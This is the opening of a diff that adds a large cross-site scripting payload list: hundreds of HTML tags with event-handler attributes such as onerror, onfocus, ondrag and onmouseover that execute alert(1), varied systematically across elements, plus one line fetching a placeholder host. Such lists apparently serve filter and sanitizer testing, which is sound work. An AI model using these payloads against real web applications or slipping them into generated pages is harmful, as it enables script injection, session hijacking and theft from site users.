@@ -1,0 +1,1000 @@
+<a draggable="true" ondrag="alert(1)">test</a>
+<a draggable="true" ondragend="alert(1)">test</a>
+<a draggable="true" ondragenter="alert(1)">test</a>
+<a draggable="true" ondragleave="alert(1)">test</a>
+<a draggable="true" ondragstart="alert(1)">test</a>
+<a id=x tabindex=1 onactivate=alert(1)></a>
+<a id=x tabindex=1 onbeforeactivate=alert(1)></a>
+<a id=x tabindex=1 onbeforedeactivate=alert(1)></a><input autofocus>
+<a id=x tabindex=1 ondeactivate=alert(1)></a><input id=y autofocus>
+<a id=x tabindex=1 onfocus=alert(1)></a>
+<a id=x tabindex=1 onfocusin=alert(1)></a>
+<a onbeforecopy="alert(1)" contenteditable>test</a>
+<a onbeforecut="alert(1)" contenteditable>test</a>
+<a onbeforepaste="alert(1)" contenteditable>test</a>
+<a onblur=alert(1) tabindex=1 id=x></a><input autofocus>
+<a onclick="alert(1)">test</a>
+<a oncontextmenu="alert(1)">test</a>
+<a oncopy="alert(1)" contenteditable>test</a>
+<a oncut="alert(1)" contenteditable>test</a>
+<a ondblclick="alert(1)">test</a>
+<a onfocusout=alert(1) tabindex=1 id=x></a><input autofocus>
+<a onkeydown="alert(1)" contenteditable>test</a>
+<a onkeypress="alert(1)" contenteditable>test</a>
+<a onkeyup="alert(1)" contenteditable>test</a>
+<a onmousedown="alert(1)">test</a>
+<a onmouseenter="alert(1)">test</a>
+<a onmouseleave="alert(1)">test</a>
+<a onmousemove="alert(1)">test</a>
+<a onmouseout="alert(1)">test</a>
+<a onmouseover="alert(1)">test</a>
+<a onmouseup="alert(1)">test</a>
+<a onpaste="alert(1)" contenteditable>test</a>
+<applet onreadystatechange=alert(1)></applet>
+<audio autoplay controls onpause=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay controls onseeked=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay controls onseeking=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay controls onvolumechange=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay onloadedmetadata=alert(1)> <source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay onplay=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio autoplay onplaying=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio controls autoplay onended=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio controls autoplay ontimeupdate=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio oncanplay=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio onloadeddata=alert(1)><source src="validaudio.wav" type="audio/wav"></audio>
+<audio src/onerror=alert(1)>
+<bdi draggable="true" ondrag="alert(1)">test</bdi>
+<bdi draggable="true" ondragend="alert(1)">test</bdi>
+<bdi draggable="true" ondragenter="alert(1)">test</bdi>
+<bdi draggable="true" ondragleave="alert(1)">test</bdi>
+<bdi draggable="true" ondragstart="alert(1)">test</bdi>
+<bdi id=x tabindex=1 onactivate=alert(1)></bdi>
+<bdi id=x tabindex=1 onbeforeactivate=alert(1)></bdi>
+<bdi id=x tabindex=1 onbeforedeactivate=alert(1)></bdi><input autofocus>
+<bdi id=x tabindex=1 ondeactivate=alert(1)></bdi><input id=y autofocus>
+<bdi onbeforecopy="alert(1)" contenteditable>test</bdi>
+<bdi onbeforecut="alert(1)" contenteditable>test</bdi>
+<bdi onbeforepaste="alert(1)" contenteditable>test</bdi>
+<bdi onblur=alert(1) tabindex=1 id=x></bdi><input autofocus>
+<bdi onclick="alert(1)">test</bdi>
+<bdi oncontextmenu="alert(1)">test</bdi>
+<bdi oncopy="alert(1)" contenteditable>test</bdi>
+<bdi oncut="alert(1)" contenteditable>test</bdi>
+<bdi ondblclick="alert(1)">test</bdi>
+<bdi onfocusout=alert(1) tabindex=1 id=x></bdi><input autofocus>
+<bdi onkeydown="alert(1)" contenteditable>test</bdi>
+<bdi onkeypress="alert(1)" contenteditable>test</bdi>
+<bdi onkeyup="alert(1)" contenteditable>test</bdi>
+<bdi onmousedown="alert(1)">test</bdi>
+<bdi onmouseenter="alert(1)">test</bdi>
+<bdi onmouseleave="alert(1)">test</bdi>
+<bdi onmousemove="alert(1)">test</bdi>
+<bdi onmouseout="alert(1)">test</bdi>
+<bdi onmouseover="alert(1)">test</bdi>
+<bdi onmouseup="alert(1)">test</bdi>
+<bdi onpaste="alert(1)" contenteditable>test</bdi>
+<bgsound id=x tabindex=1 onfocus=alert(1)></bgsound>
+<bgsound id=x tabindex=1 onfocusin=alert(1)></bgsound>
+<body onafterprint=alert(1)>
+<body onbeforeprint=alert(1)>
+<body onbeforeunload="location='javascript:alert(1)'">
+<body onerror=alert(1) onload=/>
+<body onhashchange="alert(1)">
+<body onload=alert(1)>
+<body onmessage=alert(1)>
+<body onpageshow=alert(1)>
+<body onpopstate=alert(1)>
+<body onresize="alert(1)">
+<body onscroll=alert(1)><div style=height:1000px></div><div id=x></div>
+<body onunhandledrejection=alert(1)><script>fetch('//xyz')</script>
+<body onwheel=alert(1)>
+<code draggable="true" ondrag="alert(1)">test</code>
+<code draggable="true" ondragend="alert(1)">test</code>
+<code draggable="true" ondragenter="alert(1)">test</code>
+<code draggable="true" ondragleave="alert(1)">test</code>
+<code draggable="true" ondragstart="alert(1)">test</code>
+<code id=x tabindex=1 onactivate=alert(1)></code>
+<code id=x tabindex=1 onbeforeactivate=alert(1)></code>
+<code id=x tabindex=1 onbeforedeactivate=alert(1)></code><input autofocus>
+<code id=x tabindex=1 ondeactivate=alert(1)></code><input id=y autofocus>
+<code onbeforecopy="alert(1)" contenteditable>test</code>
+<code onbeforecut="alert(1)" contenteditable>test</code>
+<code onbeforepaste="alert(1)" contenteditable>test</code>
+<code onblur=alert(1) tabindex=1 id=x></code><input autofocus>
+<code onclick="alert(1)">test</code>
+<code oncontextmenu="alert(1)">test</code>
+<code oncopy="alert(1)" contenteditable>test</code>
+<code oncut="alert(1)" contenteditable>test</code>
+<code ondblclick="alert(1)">test</code>
+<code onfocusout=alert(1) tabindex=1 id=x></code><input autofocus>
+<code onkeydown="alert(1)" contenteditable>test</code>
+<code onkeypress="alert(1)" contenteditable>test</code>
+<code onkeyup="alert(1)" contenteditable>test</code>
+<code onmousedown="alert(1)">test</code>
+<code onmouseenter="alert(1)">test</code>
+<code onmouseleave="alert(1)">test</code>
+<code onmousemove="alert(1)">test</code>
+<code onmouseout="alert(1)">test</code>
+<code onmouseover="alert(1)">test</code>
+<code onmouseup="alert(1)">test</code>
+<code onpaste="alert(1)" contenteditable>test</code>
+<colgroup id=x tabindex=1 onfocus=alert(1)></colgroup>
+<colgroup id=x tabindex=1 onfocusin=alert(1)></colgroup>
+<details ontoggle=alert(1) open>test</details>
+<div draggable="true" contenteditable>drag me</div><a ondragover=alert(1) contenteditable>drop here</a>
+<div draggable="true" contenteditable>drag me</div><a ondrop=alert(1) contenteditable>drop here</a>
+<div draggable="true" contenteditable>drag me</div><bdi ondragover=alert(1) contenteditable>drop here</bdi>
+<div draggable="true" contenteditable>drag me</div><bdi ondrop=alert(1) contenteditable>drop here</bdi>
+<div draggable="true" contenteditable>drag me</div><code ondragover=alert(1) contenteditable>drop here</code>
+<div draggable="true" contenteditable>drag me</div><code ondrop=alert(1) contenteditable>drop here</code>
+<div draggable="true" contenteditable>drag me</div><div ondragover=alert(1) contenteditable>drop here</div>
+<div draggable="true" contenteditable>drag me</div><div ondrop=alert(1) contenteditable>drop here</div>
+<div draggable="true" contenteditable>drag me</div><frameset ondragover=alert(1) contenteditable>drop here</frameset>
+<div draggable="true" contenteditable>drag me</div><frameset ondrop=alert(1) contenteditable>drop here</frameset>
+<div draggable="true" contenteditable>drag me</div><isindex ondragover=alert(1) contenteditable>drop here</isindex>
+<div draggable="true" contenteditable>drag me</div><isindex ondrop=alert(1) contenteditable>drop here</isindex>
+<div draggable="true" contenteditable>drag me</div><keygen ondragover=alert(1) contenteditable>drop here</keygen>
+<div draggable="true" contenteditable>drag me</div><keygen ondrop=alert(1) contenteditable>drop here</keygen>
+<div draggable="true" contenteditable>drag me</div><label ondragover=alert(1) contenteditable>drop here</label>
+<div draggable="true" contenteditable>drag me</div><label ondrop=alert(1) contenteditable>drop here</label>
+<div draggable="true" contenteditable>drag me</div><legend ondragover=alert(1) contenteditable>drop here</legend>
+<div draggable="true" contenteditable>drag me</div><legend ondrop=alert(1) contenteditable>drop here</legend>
+<div draggable="true" contenteditable>drag me</div><li ondragover=alert(1) contenteditable>drop here</li>
+<div draggable="true" contenteditable>drag me</div><li ondrop=alert(1) contenteditable>drop here</li>
+<div draggable="true" contenteditable>drag me</div><link ondragover=alert(1) contenteditable>drop here</link>
+<div draggable="true" contenteditable>drag me</div><link ondrop=alert(1) contenteditable>drop here</link>
+<div draggable="true" contenteditable>drag me</div><listing ondragover=alert(1) contenteditable>drop here</listing>
+<div draggable="true" contenteditable>drag me</div><listing ondrop=alert(1) contenteditable>drop here</listing>
+<div draggable="true" contenteditable>drag me</div><main ondragover=alert(1) contenteditable>drop here</main>
+<div draggable="true" contenteditable>drag me</div><main ondrop=alert(1) contenteditable>drop here</main>
+<div draggable="true" contenteditable>drag me</div><map ondragover=alert(1) contenteditable>drop here</map>
+<div draggable="true" contenteditable>drag me</div><map ondrop=alert(1) contenteditable>drop here</map>
+<div draggable="true" contenteditable>drag me</div><mark ondragover=alert(1) contenteditable>drop here</mark>
+<div draggable="true" contenteditable>drag me</div><mark ondrop=alert(1) contenteditable>drop here</mark>
+<div draggable="true" contenteditable>drag me</div><marquee ondragover=alert(1) contenteditable>drop here</marquee>
+<div draggable="true" contenteditable>drag me</div><marquee ondrop=alert(1) contenteditable>drop here</marquee>
+<div draggable="true" contenteditable>drag me</div><menu ondragover=alert(1) contenteditable>drop here</menu>
+<div draggable="true" contenteditable>drag me</div><menu ondrop=alert(1) contenteditable>drop here</menu>
+<div draggable="true" contenteditable>drag me</div><optgroup ondragover=alert(1) contenteditable>drop here</optgroup>
+<div draggable="true" contenteditable>drag me</div><optgroup ondrop=alert(1) contenteditable>drop here</optgroup>
+<div draggable="true" contenteditable>drag me</div><rtc ondragover=alert(1) contenteditable>drop here</rtc>
+<div draggable="true" contenteditable>drag me</div><rtc ondrop=alert(1) contenteditable>drop here</rtc>
+<div draggable="true" contenteditable>drag me</div><strike ondragover=alert(1) contenteditable>drop here</strike>
+<div draggable="true" contenteditable>drag me</div><strike ondrop=alert(1) contenteditable>drop here</strike>
+<div draggable="true" contenteditable>drag me</div><th ondragover=alert(1) contenteditable>drop here</th>
+<div draggable="true" contenteditable>drag me</div><th ondrop=alert(1) contenteditable>drop here</th>
+<div draggable="true" ondrag="alert(1)">test</div>
+<div draggable="true" ondragend="alert(1)">test</div>
+<div draggable="true" ondragenter="alert(1)">test</div>
+<div draggable="true" ondragleave="alert(1)">test</div>
+<div draggable="true" ondragstart="alert(1)">test</div>
+<div id=x tabindex=1 onactivate=alert(1)></div>
+<div id=x tabindex=1 onbeforeactivate=alert(1)></div>
+<div id=x tabindex=1 onbeforedeactivate=alert(1)></div><input autofocus>
+<div id=x tabindex=1 ondeactivate=alert(1)></div><input id=y autofocus>
+<div onbeforecopy="alert(1)" contenteditable>test</div>
+<div onbeforecut="alert(1)" contenteditable>test</div>
+<div onbeforepaste="alert(1)" contenteditable>test</div>
+<div onblur=alert(1) tabindex=1 id=x></div><input autofocus>
+<div onclick="alert(1)">test</div>
+<div oncontextmenu="alert(1)">test</div>
+<div oncopy="alert(1)" contenteditable>test</div>
+<div oncut="alert(1)" contenteditable>test</div>
+<div ondblclick="alert(1)">test</div>
+<div onfocusout=alert(1) tabindex=1 id=x></div><input autofocus>
+<div onkeydown="alert(1)" contenteditable>test</div>
+<div onkeypress="alert(1)" contenteditable>test</div>
+<div onkeyup="alert(1)" contenteditable>test</div>
+<div onmousedown="alert(1)">test</div>
+<div onmouseenter="alert(1)">test</div>
+<div onmouseleave="alert(1)">test</div>
+<div onmousemove="alert(1)">test</div>
+<div onmouseout="alert(1)">test</div>
+<div onmouseover="alert(1)">test</div>
+<div onmouseup="alert(1)">test</div>
+<div onpaste="alert(1)" contenteditable>test</div>
+<dt id=x tabindex=1 onfocus=alert(1)></dt>
+<dt id=x tabindex=1 onfocusin=alert(1)></dt>
+<embed src=1 onerror=alert(1) type=image/gif>
+<form onreset=alert(1)><input type=reset>
+<form onsubmit=alert(1)><input type=submit>
+<form><input oninvalid=alert(1) required><input type=submit>
+<form><input type=search onsearch=alert(1) value="Hit return" autofocus>
+<form><textarea oninvalid=alert(1) required><input type=submit>
+<frameset draggable="true" ondrag="alert(1)">test</frameset>
+<frameset draggable="true" ondragend="alert(1)">test</frameset>
+<frameset draggable="true" ondragenter="alert(1)">test</frameset>
+<frameset draggable="true" ondragleave="alert(1)">test</frameset>
+<frameset draggable="true" ondragstart="alert(1)">test</frameset>
+<frameset id=x tabindex=1 onactivate=alert(1)></frameset>
+<frameset id=x tabindex=1 onbeforeactivate=alert(1)></frameset>
+<frameset id=x tabindex=1 onbeforedeactivate=alert(1)></frameset><input autofocus>
+<frameset id=x tabindex=1 ondeactivate=alert(1)></frameset><input id=y autofocus>
+<frameset onbeforecopy="alert(1)" contenteditable>test</frameset>
+<frameset onbeforecut="alert(1)" contenteditable>test</frameset>
+<frameset onbeforepaste="alert(1)" contenteditable>test</frameset>
+<frameset onblur=alert(1) tabindex=1 id=x></frameset><input autofocus>
+<frameset onclick="alert(1)">test</frameset>
+<frameset oncontextmenu="alert(1)">test</frameset>
+<frameset oncopy="alert(1)" contenteditable>test</frameset>
+<frameset oncut="alert(1)" contenteditable>test</frameset>
+<frameset ondblclick="alert(1)">test</frameset>
+<frameset onfocusout=alert(1) tabindex=1 id=x></frameset><input autofocus>
+<frameset onkeydown="alert(1)" contenteditable>test</frameset>
+<frameset onkeypress="alert(1)" contenteditable>test</frameset>
+<frameset onkeyup="alert(1)" contenteditable>test</frameset>
+<frameset onmousedown="alert(1)">test</frameset>
+<frameset onmouseenter="alert(1)">test</frameset>
+<frameset onmouseleave="alert(1)">test</frameset>
+<frameset onmousemove="alert(1)">test</frameset>
+<frameset onmouseout="alert(1)">test</frameset>
+<frameset onmouseover="alert(1)">test</frameset>
+<frameset onmouseup="alert(1)">test</frameset>
+<frameset onpageshow=alert(1)>
+<frameset onpaste="alert(1)" contenteditable>test</frameset>
+<header id=x tabindex=1 onfocus=alert(1)></header>
+<header id=x tabindex=1 onfocusin=alert(1)></header>
+<iframe onreadystatechange=alert(1)></iframe>
+<image src/onerror=alert(1)>
+<image src=validimage.png onloadend=alert(1)>
+<image src=validimage.png onloadstart=alert(1)>
+<image srcset=1 onerror=alert(1)>
+<img src/onerror=alert(1)>
+<img src=validimage.png onloadend=alert(1)>
+<img src=validimage.png onloadstart=alert(1)>
+<img srcset=1 onerror=alert(1)>
+<input onauxclick=alert(1)>
+<input onchange=alert(1) value=xss>
+<input oninput=alert(1) value=xss>
+<input onselect=alert(1) value="XSS" autofocus>
+<input type=image onloadend=alert(1) src=validimage.png>
+<input type=image onloadstart=alert(1) src=validimage.png>
+<input type=image src=1 onerror=alert(1)>
+<ins id=x tabindex=1 onfocus=alert(1)></ins>
+<ins id=x tabindex=1 onfocusin=alert(1)></ins>
+<isindex draggable="true" ondrag="alert(1)">test</isindex>
+<isindex draggable="true" ondragend="alert(1)">test</isindex>
+<isindex draggable="true" ondragenter="alert(1)">test</isindex>
+<isindex draggable="true" ondragleave="alert(1)">test</isindex>
+<isindex draggable="true" ondragstart="alert(1)">test</isindex>
+<isindex id=x tabindex=1 onactivate=alert(1)></isindex>
+<isindex id=x tabindex=1 onbeforeactivate=alert(1)></isindex>
+<isindex id=x tabindex=1 onbeforedeactivate=alert(1)></isindex><input autofocus>
+<isindex id=x tabindex=1 ondeactivate=alert(1)></isindex><input id=y autofocus>
+<isindex onbeforecopy="alert(1)" contenteditable>test</isindex>
+<isindex onbeforecut="alert(1)" contenteditable>test</isindex>
+<isindex onbeforepaste="alert(1)" contenteditable>test</isindex>
+<isindex onblur=alert(1) tabindex=1 id=x></isindex><input autofocus>
+<isindex onclick="alert(1)">test</isindex>
+<isindex oncontextmenu="alert(1)">test</isindex>
+<isindex oncopy="alert(1)" contenteditable>test</isindex>
+<isindex oncut="alert(1)" contenteditable>test</isindex>
+<isindex ondblclick="alert(1)">test</isindex>
+<isindex onfocusout=alert(1) tabindex=1 id=x></isindex><input autofocus>
+<isindex onkeydown="alert(1)" contenteditable>test</isindex>
+<isindex onkeypress="alert(1)" contenteditable>test</isindex>
+<isindex onkeyup="alert(1)" contenteditable>test</isindex>
+<isindex onmousedown="alert(1)">test</isindex>
+<isindex onmouseenter="alert(1)">test</isindex>
+<isindex onmouseleave="alert(1)">test</isindex>
+<isindex onmousemove="alert(1)">test</isindex>
+<isindex onmouseout="alert(1)">test</isindex>
+<isindex onmouseover="alert(1)">test</isindex>
+<isindex onmouseup="alert(1)">test</isindex>
+<isindex onpaste="alert(1)" contenteditable>test</isindex>
+<isindex type=image src=1 onerror=alert(1)>
+<kbd id=x tabindex=1 onfocus=alert(1)></kbd>
+<kbd id=x tabindex=1 onfocusin=alert(1)></kbd>
+<keygen autofocus onfocus=alert(1)>
+<keygen autofocus onfocusin=alert(1)>
+<keygen draggable="true" ondrag="alert(1)">test</keygen>
+<keygen draggable="true" ondragend="alert(1)">test</keygen>
+<keygen draggable="true" ondragenter="alert(1)">test</keygen>
+<keygen draggable="true" ondragleave="alert(1)">test</keygen>
+<keygen draggable="true" ondragstart="alert(1)">test</keygen>
+<keygen id=x onfocus=alert(1)>
+<keygen id=x onfocusin=alert(1)>
+<keygen id=x tabindex=1 onactivate=alert(1)></keygen>
+<keygen id=x tabindex=1 onbeforeactivate=alert(1)></keygen>
+<keygen id=x tabindex=1 onbeforedeactivate=alert(1)></keygen><input autofocus>
+<keygen id=x tabindex=1 ondeactivate=alert(1)></keygen><input id=y autofocus>
+<keygen onbeforecopy="alert(1)" contenteditable>test</keygen>
+<keygen onbeforecut="alert(1)" contenteditable>test</keygen>
+<keygen onbeforepaste="alert(1)" contenteditable>test</keygen>
+<keygen onblur=alert(1) tabindex=1 id=x></keygen><input autofocus>
+<keygen onclick="alert(1)">test</keygen>
+<keygen oncontextmenu="alert(1)">test</keygen>
+<keygen oncopy="alert(1)" contenteditable>test</keygen>
+<keygen oncut="alert(1)" contenteditable>test</keygen>
+<keygen ondblclick="alert(1)">test</keygen>
+<keygen onfocusout=alert(1) tabindex=1 id=x></keygen><input autofocus>
+<keygen onkeydown="alert(1)" contenteditable>test</keygen>
+<keygen onkeypress="alert(1)" contenteditable>test</keygen>
+<keygen onkeyup="alert(1)" contenteditable>test</keygen>
+<keygen onmousedown="alert(1)">test</keygen>
+<keygen onmouseenter="alert(1)">test</keygen>
+<keygen onmouseleave="alert(1)">test</keygen>
+<keygen onmousemove="alert(1)">test</keygen>
+<keygen onmouseout="alert(1)">test</keygen>
+<keygen onmouseover="alert(1)">test</keygen>
+<keygen onmouseup="alert(1)">test</keygen>
+<keygen onpaste="alert(1)" contenteditable>test</keygen>
+<label draggable="true" ondrag="alert(1)">test</label>
+<label draggable="true" ondragend="alert(1)">test</label>
+<label draggable="true" ondragenter="alert(1)">test</label>
+<label draggable="true" ondragleave="alert(1)">test</label>
+<label draggable="true" ondragstart="alert(1)">test</label>
+<label id=x tabindex=1 onactivate=alert(1)></label>
+<label id=x tabindex=1 onbeforeactivate=alert(1)></label>
+<label id=x tabindex=1 onbeforedeactivate=alert(1)></label><input autofocus>
+<label id=x tabindex=1 ondeactivate=alert(1)></label><input id=y autofocus>
+<label id=x tabindex=1 onfocus=alert(1)></label>
+<label id=x tabindex=1 onfocusin=alert(1)></label>
+<label onbeforecopy="alert(1)" contenteditable>test</label>
+<label onbeforecut="alert(1)" contenteditable>test</label>
+<label onbeforepaste="alert(1)" contenteditable>test</label>
+<label onblur=alert(1) tabindex=1 id=x></label><input autofocus>
+<label onclick="alert(1)">test</label>
+<label oncontextmenu="alert(1)">test</label>
+<label oncopy="alert(1)" contenteditable>test</label>
+<label oncut="alert(1)" contenteditable>test</label>
+<label ondblclick="alert(1)">test</label>
+<label onfocusout=alert(1) tabindex=1 id=x></label><input autofocus>
+<label onkeydown="alert(1)" contenteditable>test</label>
+<label onkeypress="alert(1)" contenteditable>test</label>
+<label onkeyup="alert(1)" contenteditable>test</label>
+<label onmousedown="alert(1)">test</label>
+<label onmouseenter="alert(1)">test</label>
+<label onmouseleave="alert(1)">test</label>
+<label onmousemove="alert(1)">test</label>
+<label onmouseout="alert(1)">test</label>
+<label onmouseover="alert(1)">test</label>
+<label onmouseup="alert(1)">test</label>
+<label onpaste="alert(1)" contenteditable>test</label>
+<legend draggable="true" ondrag="alert(1)">test</legend>
+<legend draggable="true" ondragend="alert(1)">test</legend>
+<legend draggable="true" ondragenter="alert(1)">test</legend>
+<legend draggable="true" ondragleave="alert(1)">test</legend>
+<legend draggable="true" ondragstart="alert(1)">test</legend>
+<legend id=x tabindex=1 onactivate=alert(1)></legend>
+<legend id=x tabindex=1 onbeforeactivate=alert(1)></legend>
+<legend id=x tabindex=1 onbeforedeactivate=alert(1)></legend><input autofocus>
+<legend id=x tabindex=1 ondeactivate=alert(1)></legend><input id=y autofocus>
+<legend id=x tabindex=1 onfocus=alert(1)></legend>
+<legend id=x tabindex=1 onfocusin=alert(1)></legend>
+<legend onbeforecopy="alert(1)" contenteditable>test</legend>
+<legend onbeforecut="alert(1)" contenteditable>test</legend>
+<legend onbeforepaste="alert(1)" contenteditable>test</legend>
+<legend onblur=alert(1) tabindex=1 id=x></legend><input autofocus>
+<legend onclick="alert(1)">test</legend>
+<legend oncontextmenu="alert(1)">test</legend>
+<legend oncopy="alert(1)" contenteditable>test</legend>
+<legend oncut="alert(1)" contenteditable>test</legend>
+<legend ondblclick="alert(1)">test</legend>
+<legend onfocusout=alert(1) tabindex=1 id=x></legend><input autofocus>
+<legend onkeydown="alert(1)" contenteditable>test</legend>
+<legend onkeypress="alert(1)" contenteditable>test</legend>
+<legend onkeyup="alert(1)" contenteditable>test</legend>
+<legend onmousedown="alert(1)">test</legend>
+<legend onmouseenter="alert(1)">test</legend>
+<legend onmouseleave="alert(1)">test</legend>
+<legend onmousemove="alert(1)">test</legend>
+<legend onmouseout="alert(1)">test</legend>
+<legend onmouseover="alert(1)">test</legend>
+<legend onmouseup="alert(1)">test</legend>
+<legend onpaste="alert(1)" contenteditable>test</legend>
+<li draggable="true" ondrag="alert(1)">test</li>
+<li draggable="true" ondragend="alert(1)">test</li>
+<li draggable="true" ondragenter="alert(1)">test</li>
+<li draggable="true" ondragleave="alert(1)">test</li>
+<li draggable="true" ondragstart="alert(1)">test</li>
+<li id=x tabindex=1 onactivate=alert(1)></li>
+<li id=x tabindex=1 onbeforeactivate=alert(1)></li>
+<li id=x tabindex=1 onbeforedeactivate=alert(1)></li><input autofocus>
+<li id=x tabindex=1 ondeactivate=alert(1)></li><input id=y autofocus>
+<li id=x tabindex=1 onfocus=alert(1)></li>
+<li id=x tabindex=1 onfocusin=alert(1)></li>
+<li onbeforecopy="alert(1)" contenteditable>test</li>
+<li onbeforecut="alert(1)" contenteditable>test</li>
+<li onbeforepaste="alert(1)" contenteditable>test</li>
+<li onblur=alert(1) tabindex=1 id=x></li><input autofocus>
+<li onclick="alert(1)">test</li>
+<li oncontextmenu="alert(1)">test</li>
+<li oncopy="alert(1)" contenteditable>test</li>
+<li oncut="alert(1)" contenteditable>test</li>
+<li ondblclick="alert(1)">test</li>
+<li onfocusout=alert(1) tabindex=1 id=x></li><input autofocus>
+<li onkeydown="alert(1)" contenteditable>test</li>
+<li onkeypress="alert(1)" contenteditable>test</li>
+<li onkeyup="alert(1)" contenteditable>test</li>
+<li onmousedown="alert(1)">test</li>
+<li onmouseenter="alert(1)">test</li>
+<li onmouseleave="alert(1)">test</li>
+<li onmousemove="alert(1)">test</li>
+<li onmouseout="alert(1)">test</li>
+<li onmouseover="alert(1)">test</li>
+<li onmouseup="alert(1)">test</li>
+<li onpaste="alert(1)" contenteditable>test</li>
+<link draggable="true" ondrag="alert(1)">test</link>
+<link draggable="true" ondragend="alert(1)">test</link>
+<link draggable="true" ondragenter="alert(1)">test</link>
+<link draggable="true" ondragleave="alert(1)">test</link>
+<link draggable="true" ondragstart="alert(1)">test</link>
+<link id=x tabindex=1 onactivate=alert(1)></link>
+<link id=x tabindex=1 onbeforeactivate=alert(1)></link>
+<link id=x tabindex=1 onbeforedeactivate=alert(1)></link><input autofocus>
+<link id=x tabindex=1 ondeactivate=alert(1)></link><input id=y autofocus>
+<link onbeforecopy="alert(1)" contenteditable>test</link>
+<link onbeforecut="alert(1)" contenteditable>test</link>
+<link onbeforepaste="alert(1)" contenteditable>test</link>
+<link onblur=alert(1) tabindex=1 id=x></link><input autofocus>
+<link onclick="alert(1)">test</link>
+<link oncontextmenu="alert(1)">test</link>
+<link oncopy="alert(1)" contenteditable>test</link>
+<link oncut="alert(1)" contenteditable>test</link>
+<link ondblclick="alert(1)">test</link>
+<link onfocus=alert(1) id=x tabindex=1 style=display:block>
+<link onfocusin=alert(1) id=x tabindex=1 style=display:block>
+<link onfocusout=alert(1) tabindex=1 id=x></link><input autofocus>
+<link onkeydown="alert(1)" contenteditable>test</link>
+<link onkeypress="alert(1)" contenteditable>test</link>
+<link onkeyup="alert(1)" contenteditable>test</link>
+<link onmousedown="alert(1)">test</link>
+<link onmouseenter="alert(1)">test</link>
+<link onmouseleave="alert(1)">test</link>
+<link onmousemove="alert(1)">test</link>
+<link onmouseout="alert(1)">test</link>
+<link onmouseover="alert(1)">test</link>
+<link onmouseup="alert(1)">test</link>
+<link onpaste="alert(1)" contenteditable>test</link>
+<link onreadystatechange=alert(1) rel=stylesheet href=1>
+<link rel=stylesheet href=1 onerror=alert(1)>
+<listing draggable="true" ondrag="alert(1)">test</listing>
+<listing draggable="true" ondragend="alert(1)">test</listing>
+<listing draggable="true" ondragenter="alert(1)">test</listing>
+<listing draggable="true" ondragleave="alert(1)">test</listing>
+<listing draggable="true" ondragstart="alert(1)">test</listing>
+<listing id=x tabindex=1 onactivate=alert(1)></listing>
+<listing id=x tabindex=1 onbeforeactivate=alert(1)></listing>
+<listing id=x tabindex=1 onbeforedeactivate=alert(1)></listing><input autofocus>
+<listing id=x tabindex=1 ondeactivate=alert(1)></listing><input id=y autofocus>
+<listing id=x tabindex=1 onfocus=alert(1)></listing>
+<listing id=x tabindex=1 onfocusin=alert(1)></listing>
+<listing onbeforecopy="alert(1)" contenteditable>test</listing>
+<listing onbeforecut="alert(1)" contenteditable>test</listing>
+<listing onbeforepaste="alert(1)" contenteditable>test</listing>
+<listing onblur=alert(1) tabindex=1 id=x></listing><input autofocus>
+<listing onclick="alert(1)">test</listing>
+<listing oncontextmenu="alert(1)">test</listing>
+<listing oncopy="alert(1)" contenteditable>test</listing>
+<listing oncut="alert(1)" contenteditable>test</listing>
+<listing ondblclick="alert(1)">test</listing>
+<listing onfocusout=alert(1) tabindex=1 id=x></listing><input autofocus>
+<listing onkeydown="alert(1)" contenteditable>test</listing>
+<listing onkeypress="alert(1)" contenteditable>test</listing>
+<listing onkeyup="alert(1)" contenteditable>test</listing>
+<listing onmousedown="alert(1)">test</listing>
+<listing onmouseenter="alert(1)">test</listing>
+<listing onmouseleave="alert(1)">test</listing>
+<listing onmousemove="alert(1)">test</listing>
+<listing onmouseout="alert(1)">test</listing>
+<listing onmouseover="alert(1)">test</listing>
+<listing onmouseup="alert(1)">test</listing>
+<listing onpaste="alert(1)" contenteditable>test</listing>
+<main draggable="true" ondrag="alert(1)">test</main>
+<main draggable="true" ondragend="alert(1)">test</main>
+<main draggable="true" ondragenter="alert(1)">test</main>
+<main draggable="true" ondragleave="alert(1)">test</main>
+<main draggable="true" ondragstart="alert(1)">test</main>
+<main id=x tabindex=1 onactivate=alert(1)></main>
+<main id=x tabindex=1 onbeforeactivate=alert(1)></main>
+<main id=x tabindex=1 onbeforedeactivate=alert(1)></main><input autofocus>
+<main id=x tabindex=1 ondeactivate=alert(1)></main><input id=y autofocus>
+<main id=x tabindex=1 onfocus=alert(1)></main>
+<main id=x tabindex=1 onfocusin=alert(1)></main>
+<main onbeforecopy="alert(1)" contenteditable>test</main>
+<main onbeforecut="alert(1)" contenteditable>test</main>
+<main onbeforepaste="alert(1)" contenteditable>test</main>
+<main onblur=alert(1) tabindex=1 id=x></main><input autofocus>
+<main onclick="alert(1)">test</main>
+<main oncontextmenu="alert(1)">test</main>
+<main oncopy="alert(1)" contenteditable>test</main>
+<main oncut="alert(1)" contenteditable>test</main>
+<main ondblclick="alert(1)">test</main>
+<main onfocusout=alert(1) tabindex=1 id=x></main><input autofocus>
+<main onkeydown="alert(1)" contenteditable>test</main>
+<main onkeypress="alert(1)" contenteditable>test</main>
+<main onkeyup="alert(1)" contenteditable>test</main>
+<main onmousedown="alert(1)">test</main>
+<main onmouseenter="alert(1)">test</main>
+<main onmouseleave="alert(1)">test</main>
+<main onmousemove="alert(1)">test</main>
+<main onmouseout="alert(1)">test</main>
+<main onmouseover="alert(1)">test</main>
+<main onmouseup="alert(1)">test</main>
+<main onpaste="alert(1)" contenteditable>test</main>
+<map draggable="true" ondrag="alert(1)">test</map>
+<map draggable="true" ondragend="alert(1)">test</map>
+<map draggable="true" ondragenter="alert(1)">test</map>
+<map draggable="true" ondragleave="alert(1)">test</map>
+<map draggable="true" ondragstart="alert(1)">test</map>
+<map id=x tabindex=1 onactivate=alert(1)></map>
+<map id=x tabindex=1 onbeforeactivate=alert(1)></map>
+<map id=x tabindex=1 onbeforedeactivate=alert(1)></map><input autofocus>
